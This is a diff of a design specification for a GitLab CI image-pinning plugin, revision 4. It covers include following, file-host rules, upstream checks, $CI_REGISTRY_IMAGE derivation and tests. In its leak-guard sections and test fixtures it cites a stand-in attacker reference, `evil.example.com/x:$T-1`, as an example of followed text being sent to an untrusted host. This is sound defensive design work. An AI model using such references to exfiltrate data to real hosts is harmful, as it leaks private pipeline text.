-   of dropped use become occurrences (VD9, VD10). Each `Ok` use goes to the group of its
+3. **Group** (pure): drop uses of disabled kinds (rev. 4, L2: a kind with
+   `Policy::kind_off`; occurrence `pinning off by <rule>`, VD9) and uses whose ignore key
+   matches; both kinds of dropped use become occurrences (VD9, VD10). Each `Ok` use goes to the group of its
    tail leaf's site and gets the group's class (§5.5). (rev. 3, M4) Only then is each use of
    a group decided by the rule table (P §8.5) with (kind, the group's class, whose). A group
    whose uses are all `off` gets one `skipped (pinning off by <rule>)` row at its edit site
@@ -613,14 +707,16 @@ source (§6.1).
    resolver call. Rule 1 runs before every skip, including the marks of step 3 (VD38).
 4b. **Leak guard** (rev. 3, VD47) per surviving group, last of the checks: the representative
    is the first use (file order, then line) whose composed text holds no followed text. If
-   every use holds followed text, the representative is the first use, and the group is
-   looked up only if `Ctx::trusted_destination(&location)` (P §11.3) holds for its
-   `location()`, or `send-followed-text` is on; else it is
-   `skipped (text from <label> would be sent to <host>, which is not a trusted registry (leak guard))`,
-   `<label>` = the first followed file the text comes from, `<host>` = the location's host
-   (`an unknown host` when `location()` is `None`).
-5. **Resolve**: one `resolve_use` per surviving group with its representative's text (step
-   4b), plus today's `resolve` for the unclaimed per-file targets, at most `o.concurrency` in
+   every use holds followed text, the representative is the first use. (rev. 4, VD63) The
+   representative's text is parsed once, `parse_use`; `Err(skip)` skips the group with that
+   reason. The group is looked up only if `Ctx::trusted_destination(&location)` (P §11.3)
+   holds for `location(&parsed)`, or `send-followed-text` is on; else it is
+   `skipped (text from <label> would be sent to <host>, which is not a trusted registry (leak guard; allow with trusted-registries, or send-followed-text to send anyway))`
+   (rev. 4, V-Q11), `<label>` = the first followed file the text comes from, `<host>` = the
+   location's host (`an unknown host` when `location` is `None`; rev. 4, VD62: `a host
+   named in <label>` when the host's characters come from followed text).
+5. **Resolve**: one `resolve_use` per surviving group with its representative's parsed value
+   (step 4b, VD63), plus today's `resolve` for the unclaimed per-file targets, at most `o.concurrency` in
    flight across the whole plugin (VD15). The memo (§6.7 of the spec) is unchanged.
 6. **Route**: the `Plan.edits` of the representative go through `Composed::splice`. Every use
    of the group must route to the same splices; otherwise the group is
@@ -641,6 +737,10 @@ source (§6.1).
    edit site is in a context file is reported at its first use site in the run (§7); a
    group or skipped use with no site in the run gives no row, just as a context file's
    per-file targets give none. Order: route order of the file, then line, then column.
+   (rev. 4, VD62) A group that was not looked up and whose text holds followed text shows
+   its reference as written at the use site (`evil.example.com/x:$T-1`), never composed.
+10. **End of run** (rev. 4): the `send-followed-text` warning whenever the setting is on
+   (L5, §9); the orphan note in the end-of-run summary (VD61).
 
 The post-check runs `project()` over an overlay of `ProjectFiles` that serves the edited
 texts.
@@ -821,7 +921,9 @@ expansion, predefined). Both are pure.
   unaffected, and so (rev. 3, M2) are uses in include entries (a component, a project +
   `ref`): they read only computed `CI_*` values (§6.6), which no include can change. A read
   failure and a not-followed `remote:`/`template:` are `follow` warnings (P §10: shown from
-  `default` up, once per include); `follow = false` is a `verbose` note.
+  `default` up, once per include); `follow = false` is a `verbose` note. (rev. 4, V-Q9) The
+  not-followed warning reads `include <label> is not followed in this version; variable uses
+  of this pipeline are skipped` (`<label>` = `template:<name>` or `remote:<url>`).
 - **Conditional include** (`rules:` on a local or external entry): its definitions are frozen
   with `$X is defined in a conditionally included file (<f>)` (VD6). Its readers count.
 - **External includes are followed** (rev. 2, *owner* Q1; VD7, VD39–VD46; rev. 3). When
@@ -838,6 +940,8 @@ expansion, predefined). Both are pure.
     today's `is_catalog_managed`) is not a ref: unreadable (VD46, rev. 3).
   - `remote: U` and `template: T` (rev. 3, VD51): **not followed in this version** (§17);
     the include is treated as unreadable with the reason `is not followed in this version`.
+    (rev. 4) `template:` is planned through the Templates API (VD51); `remote:` stays
+    unfollowed.
   - Inside a followed project or component file, `include:local` names a file of that
     project at the same ref (research §3), fetched the same way.
   - **Sources**, first match wins (VD39, rev. 3): (1) a `[plugins.gitlab-ci.sources]` entry
@@ -848,7 +952,19 @@ expansion, predefined). Both are pure.
     origin is P on the include's host; (4) the GitLab API on the include's host. That host is
     the server of §6.5 for `project:`, and the reference's host for a component; it must be
     in the resolve set, as for C3. An unknown host makes the include unreadable (`<why>` of
-    §6.5) unless a `sources` entry maps P.
+    §6.5) unless a `sources` entry maps P. (rev. 4) Inside a followed file "the include's
+    host" is that file's **file host** (below, VD59).
+  - **File host** (rev. 4, VD59; review H1). Every followed file has one host: the host its
+    naming include was addressed to (a `project:` include in a run file: the §6.5 server;
+    in a followed file: that file's file host; a component: its host), replaced by the URL's
+    host when a `sources` URL maps the project. A local copy does not change it (the copy
+    stands for the file on that host). Include and trigger addresses written in a followed
+    file (`project:`, nested `include:local`, `trigger: project`) are requested only from
+    that file's host, by local copy or API. A nested `component:` whose host is not the
+    file host is unreadable: `include <label> could not be read (its host is not the host of
+    the file that names it)` (GitLab itself resolves components only on the instance that
+    runs the pipeline). So a followed file can make the tool send its addresses only to the
+    host it came from (S47).
   - **A local source qualifies** (rev. 3, VD48, VD49) only if it is a git checkout (a `.git`
     entry, as P §5.1) whose parsed origin path is P (and whose origin host is the include's
     host, for (2) and (3)), and it is owned by the current user (`symlink_metadata` of the
@@ -863,6 +979,16 @@ expansion, predefined). Both are pure.
     found, a reftable ref store (`extensions.refStorage`), a SHA-256 repository or a missing
     object (partial clone) → the next source. The working tree is never read (VD57). The
     `verbose` note names the directory, the ref that matched and the commit.
+  - **Check upstream** (rev. 4, VD58; *owner* round 5: the local copy is preferred, with a
+    setting to check upstream). A ref is **branch-like** when it is absent (the default
+    branch) or names no local tag (`refs/tags/R` absent in the copy) and is not a 40-hex
+    SHA. With `check-upstream` on (default outside CI; off in CI, PD33's CI rule), a want
+    at a branch-like ref asks the GitLab API on the file host first; on success the API's
+    text is used; on failure the local copy is read as before and one `follow` warning says
+    `<project>@<ref>: read from the local copy at <commit>; GitLab could not be asked
+    (<msg>)`. With it off, the local copy is read first (rev. 3 order). Tags and SHAs are
+    always read locally first. A `sources` URL and a project with no local copy are
+    unaffected (S48, S49).
 - **Merge order** (research §2, [DOC H]): each include is merged after its own nested
   includes. Later includes win. The root is merged last and wins. Mappings deep-merge key by
   key at any depth; sequences and scalars are replaced. A file included twice: the last wins.
@@ -915,16 +1041,19 @@ Child pipelines (`trigger: include:`): a parent's top-level variables and the tr
 variables are forwarded by default (`trigger:forward:yaml_variables`). A trigger job therefore
 counts as an occurrence of every variable it forwards, so a parent definition is not written
 blindly. In the child root, a name the parent forwards is skipped with `$X is forwarded from
-the parent pipeline (not modelled)` (VD19; unchanged in rev. 3, §17).
+the parent pipeline (not modelled)` (VD19; unchanged in rev. 3, §17; rev. 4, V-Q8: following
+child pipelines is planned after V1 as milestone V2a, §15.1).
 
 **Downstream pipelines** (rev. 3, *owner* round 4, VD52). A job with `trigger: project: X`
 (a string, or `trigger: {project: X, branch: B, …}`) starts X's pipeline and, unless
 `forward: {yaml_variables: false}`, passes the trigger job's effective YAML variables
 (top-level and job, after `inherit`) to it, where they rank above X's own YAML variables.
 When `follow` is on, the trigger job forwards at least one name and the pipeline has a target
-use containing `$` (VD55), X's root file is followed like an include: `.gitlab-ci.yml` of X
-at B, else at the default branch, from the sources of §6.1, label `X[@B]:.gitlab-ci.yml`,
-with its own includes. X's pipeline is evaluated as its own pipeline plus one scope above
+use containing `$` or a variable definition in a run file (VD55; rev. 4, M1), X's root file is
+followed like an include: `.gitlab-ci.yml` of X at B when `branch: B` is given, else at the
+default branch (rev. 4, L1: with B only B is read; a missing B makes X unreadable, never
+its default branch), from the sources of §6.1 on the file host of the file holding the
+trigger (VD59), label `X[@B]:.gitlab-ci.yml`, with its own includes. X's pipeline is evaluated as its own pipeline plus one scope above
 all of its variables: each forwarded name bound to the trigger job's binding (a `Part::Var`
 of the parent's definition). Then the reader rule (§5.6) applies unchanged:
 
@@ -994,20 +1123,26 @@ skipped).
 | `CI_DEPENDENCY_PROXY_GROUP_IMAGE_PREFIX` | `host:port/<root ns lowercase>/dependency_proxy/containers` | both |
 | `CI_DEPENDENCY_PROXY_DIRECT_GROUP_IMAGE_PREFIX` | `host:port/<namespace lowercase>/dependency_proxy/containers` | both |
 | `CI_REGISTRY` | `registry.gitlab.com` iff host is `gitlab.com`; self-managed: unknown, in CI too (VD21) | server |
-| `CI_REGISTRY_IMAGE` | `CI_REGISTRY/<path lowercase>` | both |
+| `CI_REGISTRY_IMAGE` | (rev. 4, VD60) the derived own registry path of P §11.2 (`env.registry_image`): `registry.gitlab.com/<path lowercase>` on gitlab.com; self-managed: the projects API's `container_registry_image_prefix`, asked only on the primary host or a host bound in the global `[hosts]`; in GitLab CI the job's `CI_REGISTRY_IMAGE` when `CI_PROJECT_PATH`/`CI_SERVER_HOST` match the origin | own registry path |
 | `CI_DEFAULT_BRANCH` | unknown, in CI too (a project setting; not `origin/HEAD`, VD21) | — |
 
 No process env name is read by the project pass (rev. 2): `GITLAB_CI`, `CI_PROJECT_DIR`, the
 names in the table, and every secret (`CI_JOB_TOKEN`, `CI_REGISTRY_PASSWORD`, …) play no part
 in the model. `CI_JOB_TOKEN` is still used for GitLab calls under D37, as today. (rev. 3) The
-policy design reads `CI_REGISTRY_IMAGE` for one purpose only, the derived trusted registry
-path in CI (P §11.2, PD36); it never becomes the value of `$CI_REGISTRY_IMAGE` here.
+policy design reads `CI_REGISTRY_IMAGE` for one purpose only, the derived own registry path
+(P §11.2, PD36). (rev. 4, *owner* round 5, VD60; reverses rev. 3, which kept it out) That
+path is also the value of `$CI_REGISTRY_IMAGE`: the caller computes it through `Ctx` and
+passes it in `env.registry_image` (§5.4 step 2b); the pass itself still reads no env. A CI
+run and a local run agree whenever the job's value and the API's answer agree, which they
+do for the same project (VD22's CI-twin property, with this one input exception).
 
 Any other predefined name (`CI_COMMIT_*`, `CI_PIPELINE_*`, `CI_JOB_*`, `CI_MERGE_REQUEST_*`,
 `CI_ENVIRONMENT_*`, …), or a `CI_`/`GITLAB_` name not in the table → `$X is set at run time`.
 A name in the table that is not known here → `$X cannot be computed here (<why>)`, where
 `<why>` ∈ {`no origin remote`, `origin is not on <host>`, `GitLab host not configured`,
-`self-managed registry host`, `a project setting`}.
+`self-managed registry host`, `a project setting`, (rev. 4, VD60) `own registry path unknown
+(<reason>)`}, `<reason>` = P §11.2's reason (for example `<host> is not the primary GitLab
+host or bound in the global [hosts]`).
 
 ### 6.6 Include entries (*owner*; research §3; propagation)
 
@@ -1021,8 +1156,12 @@ A name in the table that is not known here → `$X cannot be computed here (<why
   `$CI_SERVER_HOST`). The version must be literal at the use site. Policy is today's C3
   (`resolve_component`: host gate, catalog-managed skip, SHA → `ok`). The new text keeps the
   written prefix: the version range is replaced by the SHA, and the comment is the old version
-  (VD26). G1 builds C3b with literal hosts only (*owner*, Q6); the computed host is this
-  step's. `$CI_SERVER_FQDN` and `$CI_SERVER_HOST` take the server value of §6.5 (VD23), not
+  (VD26). G1 builds C3b with literal hosts only (*owner*, Q6) and reports a `$`-host component
+  (`$CI_SERVER_FQDN`, `$CI_SERVER_HOST`, `${CI_SERVER_FQDN}`), in both forms (the root
+  `component:` key and the `include: - component:` item), as `skipped (templated host)` with no
+  client and no request (G1's D73). (rev. 4) V1c replaces that skip in both forms: the host is
+  computed as below and the component resolves like a literal one (S8); when the server value
+  is unknown, the row is `skipped ($CI_SERVER_FQDN cannot be computed here (<why>))` (§6.5). `$CI_SERVER_FQDN` and `$CI_SERVER_HOST` take the server value of §6.5 (VD23), not
   "the configured GitLab host" as the spec's C3b row says; that row is amended (§16).
   `CI_SERVER_FQDN` has no relative URL root here (D48), so on an instance with one, the
   composed reference names the wrong path and resolving it fails (coverage gap, §10).
@@ -1030,7 +1169,9 @@ A name in the table that is not known here → `$X cannot be computed here (<why
   is `{project}@{ref}` over two scalars (§5.5), and the edit lands in `ref`.
 - Include entries inside followed files (rev. 2): nested local, project and component includes
   inherit the consumer's context (research §3), which is the same computed set here.
-  (`remote`/`template` are not followed in this version, VD51.)
+  (`remote`/`template` are not followed in this version, VD51.) (rev. 4, VD59) Their
+  addresses are sent only to the followed file's host; a nested `component:` naming another
+  host is unreadable (§6.1, S47).
 
 ### 6.7 Occurrences
 
@@ -1090,7 +1231,7 @@ R = resolved (pinned/ok/updated as decided); S = skipped (reason); E = `unresolv
 | 35 | null / list / map value | `IMG:` | S `$X has no string value` (every use that reads it) |
 | 35b | one use site, several jobs, different artifacts at a use-site edit site | `.tpl: image: …/app:$TAG-alpine` | E at the use site (rule 4) |
 | 36 | definition scalar has escapes | `"a\u0041"` | S `edit site has escapes` |
-| 37 | include component, computed host | S8 | R at use site, variable text kept |
+| 37 | include component, computed host | S8 | R at use site, variable text kept (rev. 4: replaces G1's `skipped (templated host)`, root and include forms) |
 | 38 | include component `@$VAR` (YAML-defined) | S9 | S `$VAR in include: (CI-file variables do not apply here; GitLab reads it as empty)` |
 | 39 | include `{project: $CI_PROJECT_NAMESPACE/x, ref: v1}` | — | R at `ref` |
 | 40 | include path with a variable | `local: $CI_PROJECT_NAME.yml` | followed if computed; else unfollowable (S for the pipeline's variable uses) |
@@ -1117,12 +1258,18 @@ R = resolved (pinned/ok/updated as decided); S = skipped (reason); E = `unresolv
 | 58 | (rev. 3) downstream pull of the same artifact | S36 | R at the parent's definition; the downstream site in `uses` (VD52, VD53) |
 | 59 | downstream non-pull read | S37 | S `$X is also used at <label>:l (script)` |
 | 60 | downstream not readable / not followed | S38 | S `… (forwarded to downstream X, which could not be read)` / `… (forwarded to downstream X (follow = false))` |
-| 61 | every use holds followed text, destination not trusted | S28 | S `text from <label> would be sent to <host>, which is not a trusted registry (leak guard)` (VD47) |
-| 62 | same, destination trusted, or `send-followed-text` on | S29, S30 | R; with the opt-in, one `trust` warning per run |
+| 61 | every use holds followed text, destination not trusted | S28 | S `text from <label> would be sent to <host>, which is not a trusted registry (leak guard; allow with trusted-registries, or send-followed-text to send anyway)` (VD47; rev. 4, V-Q11); `<host>` → `a host named in <label>` when the host is followed text, and the reference is printed as written (VD62) |
+| 62 | same, destination trusted, or `send-followed-text` on | S29, S30 | R; with the opt-in, one `trust` warning per run (rev. 4, L5: whenever the opt-in is on) |
 | 63 | `remote:` / `template:` include | S40 | S `include <label> is not followed in this version` for every variable use of the pipeline (VD51) |
 | 64 | include-entry use in a pipeline with an unreadable include | S34 | R as without the include (VD5, rev. 3) |
 | 65 | group with an `off` use and other uses | S35 | S `$X is also used at f:l (pinning off by <rule>)` (VD35) |
 | 66 | group whose uses are all `off` | S16, S17 | S `pinning off by <rule>` at the edit site (VD35) |
+| 67 | (rev. 4) use-site literal after `$CI_REGISTRY_IMAGE` | `image: $CI_REGISTRY_IMAGE/app:1.2` (self-managed) | R at the use site when the own registry path is known (VD60); else S `$CI_REGISTRY_IMAGE cannot be computed here (own registry path unknown (<reason>))` |
+| 68 | (rev. 4) a followed shared template reads the consumer's variable; no `$` target use here | S44 | the include is fetched (VD55 rev. 4); R or S per the reader rule |
+| 69 | (rev. 4) downstream-only pull; no `$` target use here | S45 | downstream fetched (VD55 rev. 4); R at the parent's definition |
+| 70 | (rev. 4) nested `component:` in a followed file names another host | S47 | that include unreadable; S for the pipeline's variable uses (VD59) |
+| 71 | (rev. 4) destination only in `pin.own`, every use holds followed text | S52 | S leak guard as row 61 (`pin.own` is not trust, P PD45) |
+| 72 | (rev. 4) definition pinned in a file reached only from an orphan root | S51 | R; summary note line (VD61) |
 
 ---
 
@@ -1132,13 +1279,13 @@ R = resolved (pinned/ok/updated as decided); S = skipped (reason); E = `unresolv
 |---|---|
 | A file a pipeline includes is **outside the walked set** (globs, explicit paths, a run from a subdirectory, D60-style `files`) | It is read as a **context file** (`ProjectFile.in_run = false`): its definitions, jobs and uses count, but it is never written and none of its per-file targets is reported. A group whose edit site is in a context file → `skipped ($X is defined in <f>, which is not in this run's files)` at the first use site in the run (VD2: respects the user's file selection; D60 keeps `ci/.gitlab-ci.yml` unpinned on purpose). |
 | `.gitlab-ci.yml` is not walked (run from a subdirectory, D62) | Read as context to learn the scopes (VD3). |
-| A file is **walked but no file includes it** (component templates, a CI library included by other projects, samples) | It is an orphan root (§6.1): its own top-level and job variables plus its includes (VD4). Reasons say so. Its definitions stay pinnable (rev. 2; *owner* did not object): readers this project can see block as anywhere; a consumer that sets the same variable wins over the template's value (component and include variables merge under the consumer's, propagation), and a wrong digest fails the pull loudly; a consumer that reads a partial value through its environment is R9. Consumers are not searched, not even among the run's other repositories: variables never cross projects (P §5). |
+| A file is **walked but no file includes it** (component templates, a CI library included by other projects, samples) | It is an orphan root (§6.1): its own top-level and job variables plus its includes (VD4). Reasons say so. Its definitions stay pinnable (rev. 2; *owner* did not object): readers this project can see block as anywhere; a consumer that sets the same variable wins over the template's value (component and include variables merge under the consumer's, propagation), and a wrong digest fails the pull loudly; a consumer that reads a partial value through its environment is R9. Consumers are not searched, not even among the run's other repositories: variables never cross projects (P §5). (rev. 4, VD61; *owner* round 5 deferred Q7) When such definitions were pinned or updated, the end-of-run summary ends with a note naming them and saying that other projects including them are not checked (S51). |
 | A file is included by several roots (main and a child, or two orphans) | Its uses are evaluated per root. Groups are formed across all roots. Different artifacts through one definition → rule 1. |
 | A `.gitignore`d file is included | Read as context like any other repository file. Include globs honour `.gitignore` (VD29). |
 | An include path leaves the git root | Refused: unfollowable. |
 | An **external include** (`project`, `component`; rev. 3: not `remote`, `template`, VD51) | Followed (rev. 2, §6.1): read as a context file with a label (VD42), never written, never given rows; its sites appear in `uses` and reasons. A group whose edit site is in it is skipped at the use site (row 45b). Unreadable or not followed: warning or note, and the pipeline's variable uses are skipped (VD5). |
 | A run covers **several git repositories** (a group folder, or explicit files from several repositories) | One pass per repository (P §5; §5.4): own `ProjectEnv`, roots and variable scope. One repository of the run can be another's followed source (VD39). Every pass sees the text read once at the start of the run (VD43), so pass order does not change results. |
-| A local source is a checkout on another commit than the include's ref | (rev. 3) The include's ref is read from the checkout's git objects (VD40, VD50); the working tree and its uncommitted changes play no part (VD57). A ref the checkout does not have → the next source (the API). The `verbose` note names the directory, the matched ref and the commit (§12 R1). |
+| A local source is a checkout on another commit than the include's ref | (rev. 3) The include's ref is read from the checkout's git objects (VD40, VD50); the working tree and its uncommitted changes play no part (VD57). A ref the checkout does not have → the next source (the API). The `verbose` note names the directory, the matched ref and the commit (§12 R1). (rev. 4, VD58) With `check-upstream` on (default outside CI), a branch-like ref is asked of GitLab first and the checkout is the fallback, with a warning. |
 | A downstream project (`trigger: project`) | (rev. 3) Its root file is followed as context (§6.3, VD52); never written. |
 | A use site in a context file whose definition is in a run file | The definition is pinned. The use counts in `uses` and in the sharing rules (VD2). |
 
@@ -1150,7 +1297,10 @@ Rows keep their meaning: `file:line` is where `old` is written and where `new` w
 written. Changes:
 
 - **Group row**: `file:line` = the edit site. `kind` = kind of the first use. `reference` =
-  the **composed** text (`registry.example.com/teamc-docker-virtual/golang:1.26`).
+  the **composed** text (`registry.example.com/teamc-docker-virtual/golang:1.26`); (rev. 4,
+  VD62) for a group that was not looked up and whose composed text holds followed text, the
+  first use's value as written (`evil.example.com/x:$T-1`), so followed text reaches no
+  output unless it was also sent.
   `old`/`new` = the edit-site token as today.
 - **New optional row keys** (JSON, after `reason`):
   - `variable`: the name whose definition is at `file:line` (definition edit sites only);
@@ -1178,7 +1328,10 @@ written. Changes:
 - **Warnings and notes** (rev. 2): an include or downstream pipeline that cannot be read is a
   warning (class `follow`); so is a `remote:`/`template:` include (VD51). A bad `sources`
   entry is a `follow` warning, a foreign-owned checkout and the `send-followed-text` notice
-  are `trust` warnings (VD47, VD49). The source of each followed file is a `verbose` note;
+  are `trust` warnings (VD47, VD49). (rev. 4) A branch-like file read from the local copy
+  because GitLab could not be asked is a `follow` warning (VD58); the `send-followed-text`
+  warning appears whenever the opt-in is on (L5, §5.4 step 10); the orphan-root note is a
+  summary line (VD61). The source of each followed file is a `verbose` note;
   each fetch is a `debug` line. Dedup key for followed files: (label, message), no line
   (rev. 3, L3). Channel, levels, the end-of-run summary and JSON shape follow P §10. They are
   not rows and do not change exit codes.
@@ -1224,7 +1377,15 @@ values only.
   a GitLab host, fetched through the API under the existing credential rules (D31, D37,
   D45); a host outside the resolve set (D40) makes the includes of that project unreadable
   with a `follow` warning (rev. 3, L8, VD44). Entries merge per key across layers (the nearer
-  layer wins) and win over the automatic mapping (VD39).
+  layer wins) and win over the automatic mapping (VD39). (rev. 4, VD59) The URL's host becomes
+  the file host of the files read through it; the resolve set is repository-widenable and
+  is never a trust signal (VD47).
+- (rev. 4, VD58; review M2; *owner* round 5) `[plugins.gitlab-ci] check-upstream = true |
+  false` (group and repository layers, as `follow`), env `PIN_TOOLKIT_CHECK_UPSTREAM`
+  (boolean), flag `--check-upstream` (presence only, forces on; no `--no-*` twin, T-D8;
+  designer's call). Default `defaults::PLUGINS` gitlab-ci `check_upstream: Some(ByCi { local:
+  true, ci: false })`: on outside CI, off in CI (P PD33's CI rule). `config show` prints the
+  effective value with origin `default`. Meaning: §6.1 "Check upstream"; P §9.8.
 - **Layers** (rev. 2 fixes "any layer"; rev. 3): `follow` is valid in the repository file and
   in a trusted group config, not in the global file. `[plugins.gitlab-ci.sources]` is valid in
   all three; rev. 3 adds it, and only it, to the global file's schema
@@ -1233,7 +1394,15 @@ values only.
 - **Trust keys** (rev. 3, P §11): `trusted-registries` (the safe destinations of VD47, and
   `own`), `send-followed-text` (the opt-in of VD47; env `PIN_TOOLKIT_SEND_FOLLOWED_TEXT`, flag
   `--send-followed-text`), `trusted-groups`. Their layers and defaults are P §11.6 and P §7; a
-  repository config cannot set any of them.
+  repository config cannot set any of them. (rev. 4, L5) `send-followed-text` warns on every
+  run where it is on (§5.4 step 10). (rev. 4, P PD45) `pin.own` (group and repository
+  layers) changes `whose` only and is not a trust key: it never makes a destination safe
+  (S52).
+- (rev. 4, P PD44; review M4) **Global config in CI**: not read at its default path unless
+  named with `--global-config PATH` or `PIN_TOOLKIT_GLOBAL_CONFIG`. In CI, therefore, global
+  `sources` paths, `[hosts]` bindings (which decide the file host's credentials and the
+  derived path's API host), `trusted-groups` and `send-followed-text` from the global file
+  apply only when it is named (S49 names it).
 - Nothing else is new. Predefined server values follow the existing host chain (D40,
   `--gitlab-host`, `PIN_TOOLKIT_GITLAB_HOST`, `GITLAB_URI`, `CI_SERVER_HOST`). There is no key
   for a self-managed `CI_REGISTRY` or a relative URL root (Q3 closed, *owner*: wait for a
@@ -1255,10 +1424,12 @@ impossible to express wrongly (`Composed::splice` is the only way from text to b
 | Unit, `pin_core::git::read_at` (rev. 3) | ref order of VD50 (a tag and a branch of the same name → the tag; `refs/remotes/origin/R` before `refs/heads/R`; a 40-hex SHA; no ref → `origin/HEAD`); the working tree is ignored (an uncommitted edit is not seen); a symlink or submodule tree entry refused; reftable, SHA-256 and missing-object repositories → *unusable*; owner predicate (pure over uid pairs) | repositories built in temp dirs with `gix` in the test (no `git` binary needed); a packed-refs case; reftable and SHA-256 are detected from `.git/config` (`extensions.refStorage`, `extensions.objectFormat`), so a config file is the fixture |
 | Unit, leak guard (`pin_core::run`, rev. 3) | VD47 over hand-built `Project`s: representative = first use without followed text; all uses followed → trusted / opt-in / skipped; `location() = None` → skipped; the guard runs after every other skip (VD38) | nothing |
 | Unit, `pin_gitlab_ci::vars` | §6.5 table (derived values and every unknown case; no env input); expansion tokenizer per sink; Psych typing table (VD28) | none; the Psych table is checked once against Ruby by the builder (`nix shell nixpkgs#ruby`) and frozen as a test table |
-| Unit, `pin_gitlab_ci::pipeline` | each row of §6.8, as a fixture directory → expected per-use outcome (`Ok(text, tail site)` or `Err(reason)`) and expected occurrences; roots (in-degree 0, a cycle → lowest path); `externals` wants for `project` (file list, no ref), `component` (both template paths), a local include inside a followed project file, and (rev. 3) a downstream `trigger: project` (branch, default branch, `forward: {yaml_variables: false}` → no want, `$` in `project:` → unreadable); no wants for a pipeline without a `$` target use (VD55); `remote`/`template` → the not-followed reason (VD51); the forwarded scope of a downstream pipeline (rows 58–60); the node budget (VD54) | `tests/fixtures/vars/<case>/` (multi-file; followed files served from memory) |
-| Unit, follow phase (`pin_core::run`) | source order (VD39 rev. 3: `sources` > run repository > `group_dirs` checkout > API); a local source qualifies only with a matching origin and owner (VD48, VD49); a `sources` local path from the repository layer never reaches the phase (config error); one request per external file (memo); 150 limit (VD45); one warning per (label, message); the D45 and job-token hints; `follow = false` fetches nothing | temp dirs; wiremock GitLab (Files API) |
-| E2E (pin-toolkit, wiremock registry + GitLab) | S1–S43: human + JSON + every edited file, as insta snapshots; exit codes; the end-of-run summary (stderr) | fixtures from the owner's examples, anonymised: `ex6-go-image`, `ex5-pinned`, `ex1-shared-version`, `ex4-dotenv`, `tools-image-include`, `conflict-tag`, `chain`, `component-fqdn`, `include-yaml-var`, `context-def`, `orphan-template`, `child-pipeline`; rev. 2: `variable-part-off` (S17), `push-args` (S18), `env-only-chain` (S19), `failed-composition` (S20), `group-follow` (two repositories, S21), `follow-api` (S22), `follow-unreadable` (S23), `follow-off` (S24), `conflict-context` (S25), `ci-twin` (S26); rev. 3: `classes-off` (S16), `exfil-sources` (S27), `exfil-guard` (S28; a second wiremock server stands for `evil.example.com` through the existing registry base-URL override), `trusted-registry` (S29), `send-followed-text` (S30), `local-at-ref` (S31), `sources-wrong-origin` (S32), `group-dirs-sibling` (S33), `include-entry-exempt` (S34), `mixed-off` (S35), `downstream-pull` (S36), `downstream-push` (S37), `downstream-unreadable` (S38), `no-dollar-no-fetch` (S39), `template-include` (S40), `foreign-owner` (S41), `reftable-sibling` (S42), `follow-budget` (S43) |
-| Properties | ∀ fixture: bytes outside ⋃ edits identical, **per file, across the project**; idempotent: second run has 0 edits; ∀ group: after its edits, every use composes to the planned text and every other use is unchanged (the post-check, asserted independently of the code path); VG4: ∀ existing fixture: output equals the frozen baseline (§15.1) snapshot. Rev. 2: ∀ fixture without a group folder and without a self-managed host: output with the CI job env set (`CI=true` included) equals output without it (VD22; rev. 3: the group layer and the CI-derived own registry path are the two stated exceptions, P §6.1, §11.2); ∀ followed file and ∀ checkout read as a source: bytes unchanged after the run, **working tree included** (rev. 3); ∀ group-folder fixture: output is the same for every order of its repositories (VD43). Rev. 3: ∀ fixture ∀ request in the wiremock logs: if the request carries followed text, its host is trusted or the opt-in is on (VG6); P5 over `group-follow` and `group-dirs-sibling`: rows of `app` from the group folder = rows from inside `app` (M1) | existing harness |
+| Unit, `pin_gitlab_ci::pipeline` | each row of §6.8, as a fixture directory → expected per-use outcome (`Ok(text, tail site)` or `Err(reason)`) and expected occurrences; roots (in-degree 0, a cycle → lowest path); `externals` wants for `project` (file list, no ref), `component` (both template paths), a local include inside a followed project file, and (rev. 3) a downstream `trigger: project` (branch, default branch, `forward: {yaml_variables: false}` → no want, `$` in `project:` → unreadable); (rev. 4, VD55) wants for a pipeline with a `$` target use or a run-file definition, none for a pipeline with neither (S39); (rev. 4, VD59) a nested `component:` in a followed file naming another host → unreadable; `remote`/`template` → the not-followed reason (VD51); the forwarded scope of a downstream pipeline (rows 58–60); the node budget (VD54) | `tests/fixtures/vars/<case>/` (multi-file; followed files served from memory) |
+| Unit, follow phase (`pin_core::run`) | source order (VD39 rev. 3: `sources` > run repository > `group_dirs` checkout > API); a local source qualifies only with a matching origin and owner (VD48, VD49); a `sources` local path from the repository layer never reaches the phase (config error); one request per external file (memo); 150 limit (VD45); one warning per (label, message); the D45 and job-token hints; `follow = false` fetches nothing; (rev. 4) every want's request goes to its file host (VD59); `check-upstream` (VD58): branch-like detection (no ref, a ref with no local tag, not 40-hex), API first when on, local fallback with the warning on API failure, local first when off, tags and SHAs local first either way | temp dirs; wiremock GitLab (Files API) |
+| Unit, `Plugin::parse_use` / `location` (rev. 4, VD63) | one `Parsed` per group: `location(&parsed)` and `resolve_use(…, &parsed)` see the same value; property: ∀ group ∀ request its lookup sends, the request host = the host of `location(&parsed)` | wiremock registry with a request log |
+| Unit, report rule (rev. 4, VD62) | a group not looked up whose composed text holds followed text: `reference`, rule-1/rule-4 reasons and the `policy` debug line carry the use site's text as written; the leak-guard reason prints `a host named in <label>` when the host is followed text | hand-built `Project`s |
+| E2E (pin-toolkit, wiremock registry + GitLab) | S1–S52: human + JSON + every edited file, as insta snapshots; exit codes; the end-of-run summary (stderr) | fixtures from the owner's examples, anonymised: `ex6-go-image`, `ex5-pinned`, `ex1-shared-version`, `ex4-dotenv`, `tools-image-include`, `conflict-tag`, `chain`, `component-fqdn`, `include-yaml-var`, `context-def`, `orphan-template`, `child-pipeline`; rev. 2: `variable-part-off` (S17), `push-args` (S18), `env-only-chain` (S19), `failed-composition` (S20), `group-follow` (two repositories, S21), `follow-api` (S22), `follow-unreadable` (S23), `follow-off` (S24), `conflict-context` (S25), `ci-twin` (S26); rev. 3: `classes-off` (S16), `exfil-sources` (S27), `exfil-guard` (S28; a second wiremock server stands for `evil.example.com` through the existing registry base-URL override), `trusted-registry` (S29), `send-followed-text` (S30), `local-at-ref` (S31), `sources-wrong-origin` (S32), `group-dirs-sibling` (S33), `include-entry-exempt` (S34), `mixed-off` (S35), `downstream-pull` (S36), `downstream-push` (S37), `downstream-unreadable` (S38), `no-dollar-no-fetch` (S39), `template-include` (S40), `foreign-owner` (S41), `reftable-sibling` (S42), `follow-budget` (S43); rev. 4: `shared-template-consumer-var` (S44), `downstream-only-pull` (S45), `exfil-derived-path` (S46), `file-host-nested` (S47), `check-upstream` (S48), `check-upstream-ci` (S49), `ci-registry-image` (S50), `orphan-note` (S51), `pin-own-guard` (S52) |
